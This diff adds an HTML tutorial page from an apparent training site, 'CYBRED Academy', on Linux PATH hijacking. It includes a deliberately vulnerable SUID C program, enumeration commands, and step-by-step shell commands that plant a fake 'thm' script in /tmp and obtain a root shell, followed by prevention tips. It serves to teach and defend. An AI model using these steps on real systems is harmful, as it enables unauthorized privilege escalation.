@@ -1,0 +1,738 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PATH Hijacking - CYBRED Academy</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+
+<style>
+/* Scrollbar width */
+::-webkit-scrollbar {
+    width: 6px;
+    height: 6px;
+}
+
+/* Track */
+::-webkit-scrollbar-track {
+    background: transparent;
+}
+
+/* Thumb */
+::-webkit-scrollbar-thumb {
+    background: #ff2b2b;
+    border-radius: 999px;
+}
+
+/* Hover */
+::-webkit-scrollbar-thumb:hover {
+    background: #ff4040;
+}
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+html{
+    scroll-behavior:smooth;
+}
+
+body{
+    font-family:'Inter',sans-serif;
+    background:#050505;
+    color:#fff;
+    overflow-x:hidden;
+}
+
+.container{
+    width:min(1200px,92%);
+    margin:auto;
+}
+
+section{
+    padding:80px 0;
+}
+
+.section-title{
+    text-align:center;
+    margin-bottom:50px;
+}
+
+.section-title h2{
+    font-size:2.3rem;
+    color:#ff2b2b;
+    margin-bottom:10px;
+}
+
+.section-title p{
+    color:#bbb;
+}
+
+/* Navbar */
+
+.navbar{
+    position:fixed;
+    top:0;
+    left:0;
+    width:100%;
+    z-index:1000;
+    background:rgba(5,5,5,.95);
+    backdrop-filter:blur(10px);
+    border-bottom:1px solid #151515;
+}
+
+.nav-container{
+    width:min(1200px,92%);
+    margin:auto;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    height:75px;
+}
+
+.nav-logo img{
+    height:80px;
+    width:auto;
+    display:block;
+}
+
+.nav-links{
+    display:flex;
+    gap:25px;
+}
+
+.nav-links a{
+    color:#fff;
+    text-decoration:none;
+    transition:.3s;
+    font-weight:600;
+}
+
+.nav-links a:hover{
+    color:#ff2b2b;
+}
+
+.hero{
+    padding-top:100px !important;
+}
+
+@media(max-width:768px){
+
+    .nav-container{
+        flex-direction:column;
+        height:auto;
+        padding:15px 0;
+        gap:10px;
+    }
+
+    .nav-links{
+        gap:15px;
+        flex-wrap:wrap;
+        justify-content:center;
+    }
+
+    .nav-links a{
+        font-size:.95rem;
+    }
+
+}
+
+.hero{
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    text-align:center;
+    background:
+    radial-gradient(circle at center,
+    rgba(255,0,0,.18),
+    transparent 45%),
+    #050505;
+}
+
+.hero-icon{
+    font-size:5rem;
+    margin-bottom:30px;
+    display:block;
+}
+
+.hero h1{
+    font-size:clamp(2.5rem,5vw,4.5rem);
+    margin-bottom:20px;
+}
+
+.hero p{
+    max-width:850px;
+    margin:auto;
+    color:#d0d0d0;
+    font-size:1.1rem;
+    line-height:2;
+}
+
+.cards{
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(320px,1fr));
+    gap:25px;
+}
+
+.card{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:25px;
+    transition:.3s;
+}
+
+.card:hover{
+    transform:translateY(-6px);
+    border-color:#ff2b2b;
+}
+
+.card h3{
+    color:#ff2b2b;
+    margin-bottom:15px;
+    font-size:1.4rem;
+}
+
+.card p{
+    color:#ddd;
+    line-height:1.9;
+    margin-bottom:15px;
+}
+
+.card ul{
+    padding-right:0;
+    padding-left:20px;
+    list-style-type:none;
+}
+
+.card li{
+    margin-bottom:10px;
+    color:#ddd;
+    position:relative;
+    padding-left:20px;
+}
+
+.card li::before{
+    content:"▸";
+    position:absolute;
+    left:0;
+    color:#ff2b2b;
+}
+
+.highlight{
+    background:#0d0d0d;
+}
+
+.code-block{
+    background:#000;
+    border:1px solid #222;
+    border-radius:12px;
+    padding:20px;
+    margin:20px 0;
+    overflow-x:auto;
+}
+
+.code-block pre{
+    font-family:'Courier New',monospace;
+    font-size:0.9rem;
+    color:#00ff00;
+    line-height:1.8;
+}
+
+.code-label{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    padding:4px 12px;
+    border-radius:6px;
+    font-size:0.8rem;
+    font-weight:600;
+    margin-bottom:10px;
+}
+
+.step-number{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    width:35px;
+    height:35px;
+    border-radius:50%;
+    text-align:center;
+    line-height:35px;
+    font-weight:700;
+    margin-left:10px;
+}
+
+.warning-box{
+    background:rgba(255,43,43,0.1);
+    border-left:4px solid #ff2b2b;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.warning-box strong{
+    color:#ff2b2b;
+    display:block;
+    margin-bottom:8px;
+}
+
+.note-box{
+    background:rgba(255,255,255,0.05);
+    border-left:4px solid #666;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.note-box strong{
+    color:#fff;
+    display:block;
+    margin-bottom:8px;
+}
+
+footer{
+    text-align:center;
+    padding:30px;
+    border-top:1px solid #111;
+    color:#777;
+}
+
+@media(max-width:768px){
+
+    section{
+        padding:60px 0;
+    }
+
+    .hero{
+        min-height:auto;
+        padding:70px 0;
+    }
+
+    .hero-icon{
+        font-size:3.5rem;
+    }
+
+    .hero p{
+        font-size:1rem;
+    }
+
+    .section-title h2{
+        font-size:1.8rem;
+    }
+
+}
+
+.toc{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:30px;
+    margin-bottom:40px;
+}
+
+.toc h3{
+    color:#ff2b2b;
+    margin-bottom:20px;
+    font-size:1.5rem;
+}
+
+.toc ul{
+    list-style-type:none;
+}
+
+.toc li{
+    margin-bottom:12px;
+}
+
+.toc a{
+    color:#ddd;
+    text-decoration:none;
+    transition:.3s;
+    display:block;
+    padding:8px 15px;
+    border-radius:8px;
+}
+
+.toc a:hover{
+    background:#1a1a1a;
+    color:#ff2b2b;
+    padding-left:25px;
+}
+
+</style>
+</head>
+
+<body>
+    <nav class="navbar">
+        <div class="nav-container">
+            <a href="#top" class="nav-logo">
+                <img src="CYBRED.png" alt="CYBRED">
+            </a>
+            <div class="nav-links">
+                <a href="#concept">Concept</a>
+                <a href="#enumeration">Enumeration</a>
+                <a href="#exploitation">Exploitation</a>
+                <a href="#summary">Summary</a>
+            </div>
+        </div>
+    </nav>
+
+<!-- HERO -->
+
+<section class="hero" id="top">
+    <div class="container">
+        <span class="hero-icon">🛤️</span>
+        <h1>PATH Hijacking</h1>
+        <p>
+            A comprehensive guide to exploiting the PATH environment variable in Linux systems.
+            Learn how attackers hijack executable paths to gain root access through writable directories
+            and misconfigured system binaries with SUID permissions.
+        </p>
+    </div>
+</section>
+
+<!-- TABLE OF CONTENTS -->
+
+<section>
+    <div class="container">
+        <div class="toc">
+            <h3>📑 Table of Contents</h3>
+            <ul>
+                <li><a href="#concept">1. Understanding PATH Environment Variable</a></li>
+                <li><a href="#enumeration">2. Enumeration & Reconnaissance</a></li>
+                <li><a href="#exploitation">3. Step-by-Step Exploitation</a></li>
+                <li><a href="#summary">4. Summary & Best Practices</a></li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 1: CONCEPT -->
+
+<section id="concept">
+    <div class="container">
+        <div class="section-title">
+            <h2>1. Understanding PATH Environment Variable</h2>
+            <p>How Linux finds and executes commands</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📚 What is PATH?</h3>
+                <p>
+                    PATH is an environmental variable that tells Linux where to search for executables.
+                    For any command that is not built into the shell or that is not defined with an absolute path,
+                    Linux will start searching in directories defined under <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">$PATH</code>.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>echo $PATH
+# Output:
+/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 How It Works</strong>
+                    When you type "thm" into the command line, Linux searches each directory in PATH from left to right
+                    until it finds an executable called "thm". The first match is executed.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>⚡ The Vulnerability</h3>
+                <p>
+                    If a directory for which your user has write permission is located in PATH, you could potentially
+                    hijack an application to run a script. This depends entirely on the existing configuration of the
+                    target system.
+                </p>
+                <p>
+                    The scenario below will give you a better idea of how this can be leveraged to increase privilege level.
+                    As you will see, this depends entirely on the existing configuration of the target system.
+                </p>
+                <div class="warning-box">
+                    <strong>⚠️ Critical Condition</strong>
+                    The vulnerability exists when:
+                    <ul style="margin-top:10px;">
+                        <li>A SUID binary calls another program without absolute path</li>
+                        <li>A writable directory is listed under $PATH</li>
+                        <li>The attacker can create executables in that directory</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Example Scenario</h3>
+                <p>
+                    Consider the program below. This script tries to launch a system binary called "thm",
+                    but the example can easily be replicated with any binary. Below, the code is compiled
+                    into an executable and given SUID permissions.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">C (path_exp.c)</span>
+<pre>#include&lt;unistd.h&gt;
+void main()
+{
+    setuid(0);
+    setgid(0);
+    system("thm");
+}</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>root@path-box:~# gcc path_exp.c -o program -w
+root@path-box:~# chmod u+s program
+root@path-box:~# ls -l
+total 24
+-rwsr-xr-x 1 root  root  16792 Jun 17 07:02 program
+-rw-rw-r-- 1 alper alper    76 Jun 17 06:53 path_exp.c</pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 2: ENUMERATION -->
+
+<section class="highlight" id="enumeration">
+    <div class="container">
+        <div class="section-title">
+            <h2>2. Enumeration & Reconnaissance</h2>
+            <p>Identifying vulnerable configurations</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔍 Key Questions to Ask</h3>
+                <ul>
+                    <li>What directories are located under $PATH?</li>
+                    <li>Does your current user have write privileges for any of these directories?</li>
+                    <li>Can you modify $PATH to add new directories?</li>
+                    <li>Is there a script/application you can start that will be affected by this vulnerability?</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🛠️ Finding Writable Directories</h3>
+                <p>
+                    A simple search for writable directories can be done using the find command.
+                    The output of this command can be cleaned using a simple cut and sort sequence.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>find / -type d -writable 2>/dev/null | sort -u</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Example Output</span>
+<pre>/run/user/1001/systemd/inaccessible
+/run/user/1001/systemd/propagate
+/run/user/1001/systemd/units
+/sys/fs/cgroup/user.slice/user-1001.slice
+/tmp
+/tmp/.ICE-unix
+/tmp/.X11-unix
+/tmp/.XIM-unix
+/tmp/.font-unix</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📋 Common Writable Directories</h3>
+                <ul>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/tmp</code> - Temporary files (world-writable)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/var/tmp</code> - Temporary files (world-writable)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/dev/shm</code> - Shared memory (world-writable)</li>
+                    <li>User home directories</li>
+                    <li>Custom application directories</li>
+                </ul>
+                <div class="note-box">
+                    <strong>💡 Tip</strong>
+                    The directory that will be easier to write to is probably /tmp. At this point, because /tmp
+                    is not present in PATH, you will need to add it.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Finding SUID Binaries</h3>
+                <p>
+                    Search for SUID binaries that might be vulnerable:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>find / -type f -perm -04000 -ls 2>/dev/null</pre>
+                </div>
+                <p>
+                    Then examine each binary to see if it calls other programs without absolute paths:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Check what the binary does
+strings /path/to/suid/binary
+
+# Or use ltrace/strace
+ltrace /path/to/suid/binary
+strace /path/to/suid/binary</pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 3: EXPLOITATION -->
+
+<section id="exploitation">
+    <div class="container">
+        <div class="section-title">
+            <h2>3. Step-by-Step Exploitation</h2>
+            <p>Complete walkthrough of PATH hijacking attack</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3><span class="step-number">1</span> Modify PATH Variable</h3>
+                <p>
+                    As you can see below, the <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">export PATH=/tmp:$PATH</code> command
+                    accomplishes adding /tmp to the beginning of PATH.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>john@path-box:~$ echo $PATH
+/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin
+
+john@path-box:~$ export PATH=/tmp:$PATH
+
+john@path-box:~$ echo $PATH
+/tmp:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Important</strong>
+                    /tmp must be at the BEGINNING of PATH so it's searched first. Otherwise,
+                    the legitimate "thm" might be found in another directory first.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">2</span> Create Malicious Executable</h3>
+                <p>
+                    At this point, the program binary will also look under the /tmp directory for an executable
+                    named "thm". Now that the program binary will look for a thm executable in /tmp, our next step
+                    is to create a thm binary or a script in this directory that will escalate our privileges.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>john@path-box:~$ cd /tmp
+john@path-box:~$ echo "/bin/bash" > thm
+john@path-box:~$ chmod 777 thm
+john@path-box:~$ ls -l thm
+-rwxrwxrwx 1 john john 10 Jun 17 14:36 thm</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Important</strong>
+                    You will have to give execution permission to your copy of /bin/bash. What makes a privilege
+                    escalation possible within this context is that the program binary runs with root privileges.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">3</span> Execute the SUID Binary</h3>
+                <p>
+                    Run the vulnerable SUID binary. It will search PATH, find our malicious "thm" in /tmp first,
+                    and execute it with root privileges:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>john@path-box:~$ whoami
+john
+
+john@path-box:~$ ./program
+
+root@path-box:~# whoami
+root</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Output</span>
+<pre>root@path-box:~# id
+uid=0(root) gid=0(root) groups=0(root)
+
+root@path-box:~# whoami
+root</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>✅ Success!</strong>
+                    The program binary executed our malicious "thm" with root privileges, giving us a root shell!
+                    You now have full administrative access to the system.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SUMMARY -->
+
+<section class="highlight" id="summary">
+    <div class="container">
+        <div class="section-title">
+            <h2>Summary & Best Practices</h2>
+            <p>Key takeaways and prevention strategies</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🎯 Key Takeaways</h3>
+                <ul>
+                    <li>Always check <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">echo $PATH</code> first</li>
+                    <li>Look for writable directories in PATH</li>
+                    <li>Find SUID binaries that call other programs without absolute paths</li>
+                    <li>Use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ltrace</code> or <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">strings</code> to analyze binaries</li>
+                    <li>Add writable directory to BEGINNING of PATH</li>
+                    <li>Create malicious executable with same name as called program</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🛡️ Prevention Strategies</h3>
+                <ul>
+                    <li>Always use absolute paths in scripts and binaries</li>
+                    <li>Use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">execve()</code> instead of <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">system()</code></li>
+                    <li>Remove writable directories from PATH for SUID binaries</li>
+                    <li>Use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">noexec</code> mount option for /tmp</li>
+                    <li>Regularly audit SUID/SGID binaries</li>
+                    <li>Implement AppArmor or SELinux policies</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>📚 Essential Commands</h3>
+                <ul>
+                    <li><strong>Check PATH:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">echo $PATH</code></li>
+                    <li><strong>Find SUID files:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">find / -perm -4000</code></li>
+                    <li><strong>Find writable dirs:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">find / -writable</code></li>
+                    <li><strong>Analyze binary:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ltrace /path/to/binary</code></li>
+                    <li><strong>Modify PATH:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">export PATH=/tmp:$PATH</code></li>
+                    <li><strong>Create malicious file:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">echo "/bin/bash" > /tmp/thm</code></li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🚨 Common Mistakes to Avoid</h3>
+                <ul>
+                    <li>Don't forget to make your malicious file executable (<code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">chmod +x</code>)</li>
+                    <li>Ensure writable directory is at the BEGINNING of PATH</li>
+                    <li>Verify the SUID binary actually calls the program without absolute path</li>
+                    <li>Check if the binary uses <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">system()</code> or <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">exec*()</code></li>
+                    <li>Test your malicious executable separately before using it in the attack</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<footer>
+    CYBRED Academy © 2026
+</footer>
+
+</body>
+</html>
